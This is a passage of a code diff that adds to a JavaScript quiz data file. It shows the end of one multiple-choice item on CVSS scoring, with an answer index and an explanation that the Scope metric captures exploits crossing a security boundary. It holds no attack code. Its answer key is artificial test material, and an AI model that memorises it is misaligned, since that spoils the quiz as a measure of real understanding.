+        "Integrity Impact (High vs. Low)"
+      ],
+      answerIndex: 0,
+      explanation: "CVSS Scope captures whether an exploit crosses a security boundary—such as a VM escape or XSS executing inside a victim's browser."
     }
+                                                                 
+
   ]
 };
